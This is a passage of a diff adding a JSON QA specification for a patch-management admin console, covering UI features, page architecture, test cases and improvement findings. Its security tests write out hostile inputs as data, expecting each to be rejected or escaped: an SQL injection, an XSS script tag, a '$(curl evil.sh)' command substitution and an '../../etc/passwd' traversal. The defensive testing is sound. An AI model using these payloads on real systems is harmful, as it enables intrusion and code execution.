+            { "tag": "TABLE", "text": "Dynamic Variable list — selectable table." },
+            { "tag": "TABLE", "text": "Column: Display Name." },
+            { "tag": "TABLE", "text": "Column: Variable Name." },
+            { "tag": "TABLE", "text": "Column: Description." },
+            { "tag": "DRAWER", "text": "Single-selection (maxAllowedSelection=1)." },
+            { "tag": "DRAWER", "text": "Add Selection button (add-selection-btn) injects variable into target field." },
+            { "tag": "DRAWER", "text": "Cancel button closes drawer." }
+          ]
+        },
+        {
+          "name": "Form Actions & Read-Only Mode",
+          "items": [
+            { "tag": "HEADER", "text": "Add / Update main form button (loading state)." },
+            { "tag": "HEADER", "text": "Cancel button navigates back." },
+            { "tag": "HEADER", "text": "Back link (edit page only)." },
+            { "tag": "HEADER", "text": "Dynamic title Add Registry Template / Edit Registry Template / Registry Template Details (read-only)." },
+            { "tag": "HEADER", "text": "Read-only mode hides Edit/Back/Update when disabled=true." },
+            { "tag": "FORM", "text": "Disable edit when item.canEdit === false." },
+            { "tag": "FORM", "text": "Update button disabled when template has ID + canEdit=false." },
+            { "tag": "FORM", "text": "RTL text direction support." },
+            { "tag": "PAGE LOAD", "text": "Content loader on edit mode." },
+            { "tag": "PAGE LOAD", "text": "Disabled state when disabled=true or ?disabled query." },
+            { "tag": "PAGE LOAD", "text": "Empty Registry Items default on create." },
+            { "tag": "FORM", "text": "At least one Registry Item required before submission." },
+            { "tag": "FORM", "text": "Dynamic Variable injection inserts text into Value Name / Value Data." },
+            { "tag": "PAGE LOAD", "text": "Auto-generated unique item ID per row." },
+            { "tag": "FORM", "text": "No max items limit on registry items list." }
+          ]
+        }
+      ]
+    }
+  ],
+  "arch": [
+    {
+      "name": "Patch Management",
+      "icon": "&#128737;",
+      "color": "var(--ac)",
+      "pages": [
+        { "name": "Patch Administration", "route": "/admin/patch-management/patch-settings", "icon": "&#128295;", "features": 95, "sections": [
+          { "name": "Patch Repository", "count": 15, "tags": "PAGE LOAD:4, HEADER:2, FORM:9" },
+          { "name": "Application Updates (Third-Party)", "count": 6, "tags": "PAGE LOAD:1, FORM:5" },
+          { "name": "File Server — Configuration", "count": 8, "tags": "FORM:8" },
+          { "name": "File Server — Server List", "count": 12, "tags": "TOOLBAR:3, TABLE:1, ROW ACTION:3, BULK ACTION:1, MODAL:1, FORM:3" },
+          { "name": "File Server — Credential Profile & Build", "count": 7, "tags": "TABLE:2, HEADER:1, DRAWER:2, ROW ACTION:1, PAGE LOAD:1" },
+          { "name": "Network Distribution — Bandwidth", "count": 7, "tags": "FORM:7" },
+          { "name": "Network Distribution — Relay Server", "count": 4, "tags": "FORM:4" },
+          { "name": "Patch Control — Approval Policy", "count": 3, "tags": "FORM:3" },
+          { "name": "Patch Control — Decline Policy", "count": 11, "tags": "HEADER:1, TABLE:1, FORM:7, ROW ACTION:1, PAGE LOAD:1" },
+          { "name": "OS Vendor Patches — Red Hat", "count": 7, "tags": "FORM:2, MODAL:1, TABLE:1, ROW ACTION:1, TAB:2" },
+          { "name": "OS Vendor Patches — SUSE", "count": 7, "tags": "PAGE LOAD:1, TABLE:2, ROW ACTION:1, FORM:3" },
+          { "name": "Deployment Notification", "count": 5, "tags": "PAGE LOAD:1, FORM:4" },
+          { "name": "Patch Audit", "count": 3, "tags": "HEADER:3" }
+        ] },
+        { "name": "Deployment Management", "route": "/admin/patch-management/deployment-management", "icon": "&#128230;", "features": 87, "sections": [
+          { "name": "Deployment Policy Configuration", "count": 25, "tags": "PAGE LOAD:2, HEADER:1, TABLE:1, ROW ACTION:2, FORM:19" },
+          { "name": "Remote Office Configuration", "count": 14, "tags": "PAGE LOAD:1, HEADER:1, TABLE:1, ROW ACTION:3, DRAWER:2, FORM:6" },
+          { "name": "Endpoints and Groups — Endpoint Scope", "count": 9, "tags": "PAGE LOAD:2, HEADER:2, TOOLBAR:2, TABLE:1, ROW ACTION:1, BULK ACTION:1" },
+          { "name": "Endpoints and Groups — Computer Groups", "count": 4, "tags": "HEADER:1, TABLE:1, ROW ACTION:2" },
+          { "name": "Create/Edit Computer Group (sub-page)", "count": 6, "tags": "HEADER:1, FORM:4, PAGE LOAD:1" },
+          { "name": "Agent Nomination", "count": 9, "tags": "TABLE:1, ROW ACTION:1, FORM:5, PAGE LOAD:2" }
+        ] },
+        { "name": "System Health Settings", "route": "/admin/patch-management/system-health-settings", "icon": "&#128161;", "features": 37, "sections": [
+          { "name": "Page Layout & Load", "count": 9, "tags": "PAGE LOAD:8, HEADER:1" },
+          { "name": "Settings Form", "count": 16, "tags": "FORM:16" },
+          { "name": "Form Actions & State", "count": 8, "tags": "FORM:5, PAGE LOAD:3" },
+          { "name": "Read-Only Display", "count": 4, "tags": "PAGE LOAD:4" }
+        ] },
+        { "name": "Packages", "route": "/admin/packages", "icon": "&#128230;", "features": 70, "sections": [
+          { "name": "List View", "count": 14, "tags": "PAGE LOAD:2, TOOLBAR:2, HEADER:1, TABLE:7, ROW ACTION:2" },
+          { "name": "Create/Edit — Basic Info", "count": 6, "tags": "FORM:6" },
+          { "name": "Package Type + Location", "count": 2, "tags": "FORM:2" },
+          { "name": "Shared Directory", "count": 6, "tags": "FORM:2, MODAL:1, TABLE:1, ROW ACTION:2" },
+          { "name": "Local Computer", "count": 1, "tags": "FORM:1" },
+          { "name": "MSI / MSP (fileType=msi)", "count": 4, "tags": "FORM:4" },
+          { "name": "EXE (fileType=exe)", "count": 2, "tags": "FORM:2" },
+          { "name": "Script / ZIP / Application", "count": 3, "tags": "FORM:3" },
+          { "name": "Pre/Post Installation Actions (Windows)", "count": 13, "tags": "FORM:9, TABLE:2, ROW ACTION:2" },
+          { "name": "Form Actions", "count": 5, "tags": "HEADER:5" },
+          { "name": "Conditional Visibility & Validation", "count": 14, "tags": "FORM:12, PAGE LOAD:2" }
+        ] },
+        { "name": "Registry Template", "route": "/admin/registry-template", "icon": "&#128221;", "features": 64, "sections": [
+          { "name": "List View", "count": 10, "tags": "PAGE LOAD:2, TOOLBAR:2, HEADER:1, TABLE:3, ROW ACTION:2" },
+          { "name": "Create/Edit — Basic Info", "count": 2, "tags": "FORM:2" },
+          { "name": "Registry Items Section", "count": 3, "tags": "FORM:3" },
+          { "name": "Registry Item List Table", "count": 9, "tags": "TABLE:7, ROW ACTION:2" },
+          { "name": "Registry Item Form (Inline Modal)", "count": 15, "tags": "MODAL:1, FORM:14" },
+          { "name": "Dynamic Variable Drawer", "count": 8, "tags": "DRAWER:4, TABLE:4" },
+          { "name": "Form Actions & Read-Only Mode", "count": 15, "tags": "HEADER:5, FORM:7, PAGE LOAD:3" }
+        ] }
+      ]
+    }
+  ],
+  "tests": [
+    { "id": "S1", "name": "Admin > Patch Management card shows 5 tiles", "steps": "Open admin page", "expected": "5 tiles visible", "priority": "P0", "auto": "Auto" },
+    { "id": "S2", "name": "Patch Administration loads", "steps": "Navigate route", "expected": "Repository tab active", "priority": "P0", "auto": "Auto" },
+    { "id": "S3", "name": "Deployment Management loads", "steps": "Navigate route", "expected": "Deployment Policy tab active", "priority": "P0", "auto": "Auto" },
+    { "id": "S4", "name": "System Health Settings loads", "steps": "Navigate route", "expected": "Read-only card visible", "priority": "P0", "auto": "Auto" },
+    { "id": "S5", "name": "Packages list loads", "steps": "Navigate route", "expected": "Columns visible", "priority": "P0", "auto": "Auto" },
+    { "id": "S6", "name": "Registry Template list loads", "steps": "Navigate route", "expected": "Columns visible", "priority": "P0", "auto": "Auto" },
+    { "id": "S7", "name": "Update Now triggers API with spinner", "steps": "Click Update Now", "expected": "API called, spinner", "priority": "P0", "auto": "Semi" },
+    { "id": "S8", "name": "Create Deployment Policy", "steps": "Fill form + save", "expected": "Appears in list", "priority": "P0", "auto": "Auto" },
+    { "id": "S9", "name": "Create Remote Office", "steps": "Fill form + managed computers + save", "expected": "Appears in list", "priority": "P0", "auto": "Auto" },
+    { "id": "S10", "name": "Create Computer Group", "steps": "Fill form + save", "expected": "Appears in list", "priority": "P0", "auto": "Auto" },
+    { "id": "S11", "name": "Edit System Health thresholds", "steps": "Click pencil, adjust, Update", "expected": "Success toast", "priority": "P0", "auto": "Auto" },
+    { "id": "S12", "name": "Create Windows MSI Package", "steps": "Fill required fields, save", "expected": "Appears in list", "priority": "P0", "auto": "Semi" },
+    { "id": "S13", "name": "Create Registry Template with item", "steps": "Name + 1 item + save", "expected": "Appears in list", "priority": "P0", "auto": "Auto" },
+    { "id": "S14", "name": "Edit existing Package", "steps": "Open + modify + update", "expected": "Updated successfully", "priority": "P0", "auto": "Auto" },
+    { "id": "S15", "name": "Delete Deployment Policy", "steps": "Click delete + confirm", "expected": "Removed", "priority": "P0", "auto": "Auto" },
+    { "id": "S16", "name": "Delete Package", "steps": "Click delete + confirm", "expected": "Removed", "priority": "P0", "auto": "Auto" },
+    { "id": "S17", "name": "Add computer to Endpoint Scope", "steps": "Open Add Computer drawer, select, add", "expected": "Added to scope", "priority": "P0", "auto": "Auto" },
+    { "id": "S18", "name": "Delete endpoint refreshes license count", "steps": "Delete row", "expected": "Counter updated", "priority": "P0", "auto": "Semi" },
+    { "id": "S19", "name": "Set SUSE Registration Code", "steps": "Open popover + save", "expected": "updateSuseTokenApi invoked", "priority": "P0", "auto": "Semi" },
+    { "id": "S20", "name": "Patch Audit shows date range + download dropdown", "steps": "Load + click download", "expected": "PDF/Excel options", "priority": "P0", "auto": "Auto" },
+    { "id": "1.1.3", "name": "Update Now disabled during sync", "steps": "Mock running", "expected": "Button disabled + spinner", "priority": "P0", "auto": "Auto" },
+    { "id": "1.1.5", "name": "Recurring Start Hour required when enabled", "steps": "Blank + submit", "expected": "Validation error", "priority": "P0", "auto": "Auto" },
+    { "id": "1.1.7", "name": "Platform multi-select disabled on edit", "steps": "Edit record", "expected": "Disabled", "priority": "P1", "auto": "Auto" },
+    { "id": "1.3.2", "name": "Older Release Months range 3-24", "steps": "Enter 2 or 25", "expected": "Error", "priority": "P1", "auto": "Auto" },
+    { "id": "1.4.3", "name": "Test Connection confirmation modal", "steps": "Click icon", "expected": "Modal + processing state", "priority": "P0", "auto": "Semi" },
+    { "id": "1.4.7", "name": "Bulk Upgrade visible when filter != Archived", "steps": "Active filter", "expected": "Upgrade visible", "priority": "P1", "auto": "Auto" },
+    { "id": "1.5.3", "name": "Windows build accepts only .msi", "steps": "Upload .exe", "expected": "Rejected", "priority": "P1", "auto": "Auto" },
+    { "id": "1.6.3", "name": "Bandwidth max 104857600", "steps": "Enter 104857601", "expected": "Error", "priority": "P1", "auto": "Auto" },
+    { "id": "1.8.2", "name": "Approval Hour input conditional on Test-and-Approve", "steps": "Select option", "expected": "Input visible + required", "priority": "P0", "auto": "Auto" },
+    { "id": "1.10.2", "name": "RH method change confirmation modal", "steps": "Switch modes, confirm", "expected": "Update API called", "priority": "P0", "auto": "Semi" },
+    { "id": "1.11.3", "name": "SUSE Registration Code required", "steps": "Blank + save", "expected": "Error", "priority": "P0", "auto": "Auto" },
+    { "id": "1.12.1", "name": "Deployment Notification frequency 1-24", "steps": "0 or 25", "expected": "Error", "priority": "P1", "auto": "Auto" },
+    { "id": "1.13.3", "name": "Patch Audit Download hidden when list empty", "steps": "Empty state", "expected": "Hidden", "priority": "P2", "auto": "Auto" },
+    { "id": "2.1.3", "name": "To Time must be 120+ min after From", "steps": "Invalid range", "expected": "Error", "priority": "P0", "auto": "Auto" },
+    { "id": "2.1.8", "name": "Notification message 1-255 chars", "steps": "Empty or 300 chars", "expected": "Error", "priority": "P1", "auto": "Auto" },
+    { "id": "2.1.9", "name": "Force Deployment Days 1-5", "steps": "0 or 6", "expected": "Error", "priority": "P1", "auto": "Auto" },
+    { "id": "2.2.3", "name": "Managed Computer required on submit", "steps": "Empty", "expected": "Error", "priority": "P0", "auto": "Auto" },
+    { "id": "2.2.6", "name": "Edit hidden when !updateableOob", "steps": "OOB record", "expected": "Hidden", "priority": "P1", "auto": "Auto" },
+    { "id": "2.3.4", "name": "Endpoint delete confirmation wording", "steps": "Click delete", "expected": "Confirm remove Computer?", "priority": "P0", "auto": "Auto" },
+    { "id": "2.6.1", "name": "Agent Nomination Category disabled", "steps": "Open form", "expected": "Dropdown disabled", "priority": "P1", "auto": "Auto" },
+    { "id": "3.4", "name": "Highly Vulnerable numeric validation", "steps": "Negative or max+1", "expected": "Error", "priority": "P1", "auto": "Auto" },
+    { "id": "3.6", "name": "precision:0 — decimals rejected", "steps": "Enter 1.5", "expected": "Truncated/rejected", "priority": "P2", "auto": "Auto" },
+    { "id": "3.10", "name": "Cancel reverts unsaved changes", "steps": "Edit + cancel", "expected": "formData reset", "priority": "P1", "auto": "Auto" },
+    { "id": "4.2.4", "name": "Package OS change resets form", "steps": "Change OS", "expected": "Files/paths/actions cleared", "priority": "P1", "auto": "Auto" },
+    { "id": "4.2.5", "name": "Architecture required when fileType != script", "steps": "Switch to EXE", "expected": "Required", "priority": "P1", "auto": "Auto" },
+    { "id": "4.6.1", "name": "MSI Install file name + args required", "steps": "Blank", "expected": "Errors", "priority": "P0", "auto": "Auto" },
+    { "id": "4.7.1", "name": "Pre/Post sections Windows only", "steps": "Switch to Mac", "expected": "Hidden", "priority": "P1", "auto": "Auto" },
+    { "id": "4.7.5", "name": "File attachment .vbs/.ps1/.bat only", "steps": "Other ext", "expected": "Rejected", "priority": "P1", "auto": "Auto" },
+    { "id": "5.2.4", "name": "At least 1 Registry Item required", "steps": "Submit empty", "expected": "Error", "priority": "P0", "auto": "Auto" },
+    { "id": "5.3.4", "name": "add_key/delete_key hides type/name/data fields", "steps": "Select", "expected": "Fields hidden", "priority": "P1", "auto": "Auto" },
+    { "id": "5.3.5", "name": "delete_value hides only Value Data", "steps": "Select", "expected": "Only Value Data hidden", "priority": "P1", "auto": "Auto" },
+    { "id": "5.4.2", "name": "Dynamic Variable single-selection only", "steps": "Try multi-select", "expected": "Only 1 allowed", "priority": "P1", "auto": "Auto" },
+    { "id": "Na1", "name": "Deployment To < From blocked", "steps": "Invalid range", "expected": "Error", "priority": "P0", "auto": "Auto" },
+    { "id": "Na3", "name": "Older Release Months = 2 below min", "steps": "Enter 2", "expected": "Error", "priority": "P1", "auto": "Auto" },
+    { "id": "Na7", "name": "Package name with SQL injection payload", "steps": "';DROP TABLE", "expected": "Text escaped", "priority": "P0", "auto": "Auto" },
+    { "id": "Nb2", "name": "Delete File Server in use prevented/cascaded", "steps": "Attempt delete", "expected": "Error or cascade", "priority": "P1", "auto": "Semi" },
+    { "id": "Nb3", "name": "Update Now double-click prevented", "steps": "Rapid click", "expected": "Second call ignored", "priority": "P0", "auto": "Auto" },
+    { "id": "R1.1", "name": "Admin sees all 5 tiles", "steps": "Login admin", "expected": "All visible", "priority": "P0", "auto": "Auto" },
+    { "id": "R2.1", "name": "Technician without admin.patch_management", "steps": "Remove role", "expected": "Patch tiles hidden", "priority": "P0", "auto": "Auto" },
+    { "id": "R5.1", "name": "Missing PATCH license hides tiles", "steps": "License drop", "expected": "Hidden", "priority": "P1", "auto": "Auto" },
+    { "id": "Sec1", "name": "Package Name XSS escaped", "steps": "<script>alert(1)</script>", "expected": "Escaped", "priority": "P0", "auto": "Auto" },
+    { "id": "Sec8", "name": "IDOR — other tenant package URL", "steps": "Modify ID", "expected": "403/404", "priority": "P0", "auto": "Manual" },
+    { "id": "Sec14", "name": "SUSE token never in GET response", "steps": "GET repo", "expected": "Redacted", "priority": "P0", "auto": "Auto" },
+    { "id": "Sec18", "name": "CSRF token required on POST/PATCH/DELETE", "steps": "Omit", "expected": "403", "priority": "P0", "auto": "Auto" },
+    { "id": "Sec20", "name": "Package command shell meta rejected", "steps": "$(curl evil.sh)", "expected": "Rejected or escaped", "priority": "P0", "auto": "Auto" },
+    { "id": "Sec22", "name": "Path Entry ../ traversal rejected", "steps": "../../etc/passwd", "expected": "Rejected", "priority": "P0", "auto": "Auto" }
+  ],
+  "improvements": [
+    { "id": "C1", "category": "Security", "issue": "Package commands (EXE/Script/ZIP) accept arbitrary shell strings with only client-side subject validation.", "where": "packages create.vue / edit.vue", "suggestion": "Server-side reject shell metacharacters; prefer argv arrays over concatenated strings.", "impact": "Code exec on all managed endpoints if malicious package uploaded.", "severity": "critical" },
+    { "id": "C2", "category": "Security", "issue": "Package shared-directory Path Entry accepts any string.", "where": "Package path entry popover", "suggestion": "Server-side path validation: reject .. segments, enforce UNC / absolute-only patterns.", "impact": "Lateral file access on endpoints; privilege escalation.", "severity": "critical" },
+    { "id": "C3", "category": "Security", "issue": "SUSE Registration Code transit/logging guarantees not visible.", "where": "suse-enterprise-linux.vue", "suggestion": "Verify TLS + redact in access logs + never return token in GET.", "impact": "Subscription token leak = attacker consumes entitlements.", "severity": "critical" },
+    { "id": "C4", "category": "UX", "issue": "No unsaved-changes guard on complex forms.", "where": "Deployment Policy / Package / Registry Template", "suggestion": "beforeRouteLeave + beforeunload guard with confirm dialog.", "impact": "Admins lose 5-15 minutes by accidental Cancel/Back.", "severity": "critical" },
+    { "id": "C5", "category": "UX", "issue": "Update Now race window — disabled on processing only.", "where": "patch-settings components", "suggestion": "Disable immediately on click; processing=true synchronously.", "impact": "Duplicate sync triggered → contention.", "severity": "critical" },
+    { "id": "C6", "category": "Security", "issue": "Dynamic Variable injection in Value Data lacks sanitization.", "where": "Registry Template dynamic variable drawer", "suggestion": "Server-side validate variable values; sanitize special chars per registry key type.", "impact": "Registry corruption / code exec on endpoints.", "severity": "critical" },
+    { "id": "C7", "category": "UX", "issue": "Destructive confirmations lack dependency impact text.", "where": "All delete confirmations", "suggestion": "Show dependency count + explicit warning.", "impact": "Admins delete live items breaking downstream flows.", "severity": "critical" },
+    { "id": "C8", "category": "Performance", "issue": "Endpoint Scope table has no virtualization.", "where": "Endpoint Scope tab", "suggestion": "FlotoScrollView windowed rendering OR server-side pagination.", "impact": "Admin page unusable on large tenants.", "severity": "critical" },
+    { "id": "C9", "category": "UX", "issue": "File Server Build History drawer only searchable — no platform/status filters.", "where": "File Server Build sub-tab", "suggestion": "Add dropdown filters.", "impact": "Hard to find recent failures.", "severity": "critical" },
+    { "id": "C10", "category": "A11y", "issue": "Status dots color-only (green=active, yellow=inactive).", "where": "Endpoint Scope / File Server / Poller", "suggestion": "aria-label + shape/text marker.", "impact": "WCAG 2.1 AA failure.", "severity": "critical" },
+    { "id": "R1", "category": "UX", "issue": "No progress bar during patch sync.", "where": "Patch Repository tab", "suggestion": "Show percent + current step.", "impact": "Reduces 'is it stuck?' tickets.", "severity": "recommended" },
+    { "id": "R2", "category": "UX", "issue": "Deployment Time validation fires only on submit.", "where": "Deployment Policy form", "suggestion": "Real-time watcher.", "impact": "Faster feedback.", "severity": "recommended" },
+    { "id": "R3", "category": "UX", "issue": "Allow Postpone Intervals has no preset chips.", "where": "Deployment Policy", "suggestion": "Preset chips (15m/1h/4h).", "impact": "Fewer clicks.", "severity": "recommended" },
+    { "id": "R4", "category": "UX", "issue": "Package OS change silently resets files.", "where": "Package form", "suggestion": "Confirmation dialog.", "impact": "Prevents data loss.", "severity": "recommended" },
+    { "id": "R5", "category": "UX", "issue": "Packages list has no OS / Type filter.", "where": "Package list", "suggestion": "Add filter dropdowns.", "impact": "Faster browsing.", "severity": "recommended" },
+    { "id": "R6", "category": "UX", "issue": "Registry Template items not drag-reorderable.", "where": "Registry Template form", "suggestion": "Drag handle per row.", "impact": "Fix order without recreating.", "severity": "recommended" },
+    { "id": "R7", "category": "UX", "issue": "Dynamic Variable drawer single-select only.", "where": "Registry dynamic variable drawer", "suggestion": "Multi-select for Value Data field.", "impact": "Complex dynamic values supported.", "severity": "recommended" },
+    { "id": "R8", "category": "UX", "issue": "Deployment Policy notification preview missing.", "where": "Deployment Policy notification section", "suggestion": "Add live preview card.", "impact": "Prevents broken notifications.", "severity": "recommended" },
+    { "id": "R9", "category": "UX", "issue": "File Server Test Connection has no history.", "where": "File Server list", "suggestion": "Last Test Result column or tooltip.", "impact": "Reduces redundant tests.", "severity": "recommended" },
+    { "id": "R10", "category": "UX", "issue": "Agent Nomination Last Sync lacks relative time.", "where": "Agent Nomination tab", "suggestion": "Show relative beside absolute.", "impact": "Readability.", "severity": "recommended" },
+    { "id": "R11", "category": "UX", "issue": "System Health Settings has no Reset to Defaults button.", "where": "System Health Settings", "suggestion": "Add Reset button.", "impact": "Recovery path after misconfig.", "severity": "recommended" },
+    { "id": "R12", "category": "UX", "issue": "Patch Audit lacks preset filters (Last 24h/7d/month).", "where": "Patch Audit tab", "suggestion": "Add preset chips.", "impact": "Faster triage.", "severity": "recommended" },
+    { "id": "R13", "category": "Performance", "issue": "Patch Audit Download generates full export client-side.", "where": "Patch Audit tab", "suggestion": "Server-side async job + toast notification.", "impact": "Avoid browser freeze on large results.", "severity": "recommended" },
+    { "id": "R14", "category": "Performance", "issue": "Remote Office Managed Computer selector re-fetches full list every open.", "where": "Remote Office form", "suggestion": "Cache with TTL; paginate with search.", "impact": "Faster form open.", "severity": "recommended" },
+    { "id": "R15", "category": "Performance", "issue": "Pre/Post Action rows re-render entire sortable list per change.", "where": "Package form", "suggestion": "v-memo or indexed keys.", "impact": "Smoother drag/edit.", "severity": "recommended" },
+    { "id": "R16", "category": "A11y", "issue": "Drag handles don't announce drag state to screen readers.", "where": "Sortable lists", "suggestion": "aria-grabbed / aria-dropeffect.", "impact": "Keyboard users can't reorder.", "severity": "recommended" },
+    { "id": "R17", "category": "A11y", "issue": "Modal confirmations lack focus trap.", "where": "All confirmation modals", "suggestion": "Focus trap on open + restore on close.", "impact": "Keyboard users get lost.", "severity": "recommended" },
+    { "id": "R18", "category": "A11y", "issue": "Password input (SUSE code) has no show/hide toggle.", "where": "SUSE registration popover", "suggestion": "Eye-icon toggle.", "impact": "Fewer paste errors.", "severity": "recommended" },
+    { "id": "R19", "category": "Security", "issue": "Patch Audit export doesn't filter by role on sensitive fields.", "where": "Patch Audit export", "suggestion": "Server-side field filtering by role.", "impact": "Least-privilege on export.", "severity": "recommended" },
+    { "id": "R20", "category": "Security", "issue": "No rate-limiting on Update Now / Test Connection / SUSE code.", "where": "Multiple", "suggestion": "Server rate limits + client debounce.", "impact": "Prevents self-DoS / API abuse.", "severity": "recommended" },
+    { "id": "R21", "category": "Code Quality", "issue": "Patch Admin page = single 1000+ line file with 8 tabs.", "where": "patch-administration.vue", "suggestion": "Split tabs into top-level components.", "impact": "Easier to test/refactor.", "severity": "recommended" },
+    { "id": "R22", "category": "Code Quality", "issue": "Duplicate file upload / extension check logic.", "where": "Multiple", "suggestion": "Extract useFileUploadValidation composable.", "impact": "DRY.", "severity": "recommended" },
+    { "id": "R23", "category": "Code Quality", "issue": "Nested v-if chains in Deployment Policy form.", "where": "Deployment Policy form", "suggestion": "useDeploymentPolicyVisibility composable.", "impact": "Testable visibility rules.", "severity": "recommended" },
+    { "id": "R24", "category": "Code Quality", "issue": "Hard-coded time-unit options scattered.", "where": "Multiple", "suggestion": "Centralize in timeUnitOptions.js.", "impact": "Consistent labels.", "severity": "recommended" },
+    { "id": "O1", "category": "Polish", "issue": "SUSE Setup Instructions static — no progress markers.", "where": "SUSE tab", "suggestion": "Checkbox per step with localStorage persistence.", "impact": "Visible onboarding progress.", "severity": "low" },
+    { "id": "O2", "category": "Polish", "issue": "Patch Audit Download button dropdown only on hover.", "where": "Patch Audit", "suggestion": "Chevron icon indicating dropdown.", "impact": "Discoverability.", "severity": "low" },
+    { "id": "O3", "category": "Polish", "issue": "Delete confirmation wording inconsistent.", "where": "Multiple", "suggestion": "Standardize to confirm_delete_item.", "impact": "Consistency.", "severity": "low" },
+    { "id": "O4", "category": "Polish", "issue": "Read-only title suffix inconsistent (Package Details vs Registry Template Details).", "where": "Packages + Registry", "suggestion": "Standardize.", "impact": "Consistency.", "severity": "low" },
+    { "id": "O5", "category": "Polish", "issue": "Form errors don't specify field.", "where": "Multiple", "suggestion": "'Name is required' with field label.", "impact": "Faster error resolution.", "severity": "low" },
+    { "id": "O6", "category": "Polish", "issue": "Build History drawer has no Escape close shortcut.", "where": "File Server Build", "suggestion": "Keyboard listener.", "impact": "Power-user speed.", "severity": "low" },
+    { "id": "O7", "category": "Polish", "issue": "Agent Nomination disabled dropdowns have no explanation.", "where": "Agent Nomination", "suggestion": "Tooltip 'Auto-managed — contact support'.", "impact": "User clarity.", "severity": "low" },
+    { "id": "RR1", "category": "UX", "issue": "Technician with only admin.deployment sees empty Patch Admin.", "where": "Technician view", "suggestion": "Informative empty state.", "impact": "Clarity.", "severity": "recommended" },
+    { "id": "RR2", "category": "Security", "issue": "Computer Group save doesn't check scope over selected computers.", "where": "Computer Group", "suggestion": "Server-side scope validation.", "impact": "Prevents unauthorized group mgmt.", "severity": "recommended" },
+    { "id": "RR3", "category": "UX", "issue": "No view-only indicator when edits disabled.", "where": "Technician read-only", "suggestion": "Yellow banner 'Read-only mode'.", "impact": "Clarity.", "severity": "low" },
+    { "id": "T1", "category": "Testing", "issue": "Cypress smoke coverage gap.", "where": "E2E suite", "suggestion": "Add 20 smoke flows.", "impact": "Regression prevention.", "severity": "recommended" },
+    { "id": "T2", "category": "Testing", "issue": "No Playwright coverage of Deployment Policy nested conditionals.", "where": "E2E suite", "suggestion": "Add conditional-tree tests.", "impact": "Less regression.", "severity": "recommended" },
+    { "id": "T3", "category": "Testing", "issue": "No mock SUSE / Red Hat sandbox in dev.", "where": "Dev harness", "suggestion": "Mock providers for token flow.", "impact": "Automated OS vendor coverage.", "severity": "recommended" },
+    { "id": "T4", "category": "Testing", "issue": "No fixture factory for 5 package types × OS combos.", "where": "Test fixtures", "suggestion": "Central factory.", "impact": "Less boilerplate.", "severity": "low" },
+    { "id": "T5", "category": "Testing", "issue": "No visual regression on Build History / Export drawers.", "where": "Visual tests", "suggestion": "Playwright visual diffs.", "impact": "Prevents UI regressions.", "severity": "recommended" },
+    { "id": "T6", "category": "Testing", "issue": "No integration test for bulk endpoint operations.", "where": "Integration tests", "suggestion": "Add harness.", "impact": "Error paths stop regressing silently.", "severity": "recommended" }
+  ]
+}
